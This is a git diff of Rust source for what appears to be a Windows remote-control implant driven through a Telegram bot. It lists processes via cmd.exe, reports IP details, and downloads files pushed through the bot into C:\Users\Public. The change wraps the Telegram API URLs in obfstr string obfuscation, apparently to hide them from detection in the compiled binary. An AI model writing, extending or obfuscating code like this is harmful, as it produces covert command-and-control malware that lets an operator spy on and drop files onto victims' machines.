@@ -4,6 +4,7 @@ use std::path::Path;
 use reqwest::blocking::Client;
 use crate::telegram::{send_message, send_file, escape_html};
 use crate::config;
+use obfstr::obfstr;
 
 pub fn ps(client: &Client) {
     let out = Command::new("cmd.exe").args(["/C", "tasklist /FO TABLE /NH"]).output();
@@ -87,7 +88,7 @@ pub fn ipinfo(client: &Client) {
 }
 
 pub fn upload(client: &Client, file_id: &str, file_name: &str) {
-    let url = format!("https://api.telegram.org/bot{}/getFile?file_id={}", config::bot_token(), file_id);
+    let url = obfstr!("https://api.telegram.org/bot").to_string() + &config::bot_token() + obfstr!("/getFile?file_id=") + file_id;
     let resp = client.get(&url).send();
     let file_path = match resp {
         Ok(r) => {
@@ -97,7 +98,7 @@ pub fn upload(client: &Client, file_id: &str, file_name: &str) {
         Err(_) => return,
     };
     if file_path.is_empty() { return send_message(client, "<b>Error</b>\n<pre>getFile failed</pre>"); }
-    let dl_url = format!("https://api.telegram.org/file/bot{}/{}", config::bot_token(), file_path);
+    let dl_url = obfstr!("https://api.telegram.org/file/bot").to_string() + &config::bot_token() + obfstr!("/") + &file_path;
     let safe_name = std::path::Path::new(file_name).file_name().map(|n| n.to_string_lossy().to_string()).unwrap_or_else(|| "uploaded.bin".into()); let target = format!("C:\\Users\\Public\\{}", safe_name);
     let resp = client.get(&dl_url).send();
     match resp {
